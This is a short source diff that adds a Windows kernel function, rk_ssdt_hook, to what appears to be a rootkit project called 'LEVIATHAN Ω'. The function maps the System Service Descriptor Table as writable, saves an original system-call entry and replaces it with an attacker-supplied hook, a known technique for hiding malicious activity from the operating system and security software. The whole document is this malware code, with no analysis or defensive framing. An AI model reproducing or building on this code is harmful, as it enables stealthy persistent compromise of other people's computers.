@@ -1,1 +1,2 @@
-// LEVIATHAN Ω — kernel/ssdt_hook.c
+#include "../include/leviathan.h"
+NTSTATUS rk_ssdt_hook(ULONG idx,PVOID hk,PVOID*orig){ULONG_PTR*ssdt=rk_get_ssdt_base();if(!ssdt)return STATUS_UNSUCCESSFUL;PMDL mdl=IoAllocateMdl(ssdt,0x1000,FALSE,FALSE,0);MmProbeAndLockPages(mdl,KernelMode,IoModifyAccess);PVOID mp=MmMapLockedPagesSpecifyCache(mdl,KernelMode,MmNonCached,0,FALSE,NormalPagePriority);ULONG_PTR*ms=(ULONG_PTR*)mp;*orig=(PVOID)ms[idx];ms[idx]=(ULONG_PTR)hk;MmUnmapLockedPages(mp,mdl);MmUnlockPages(mdl);IoFreeMdl(mdl);return STATUS_SUCCESS;}
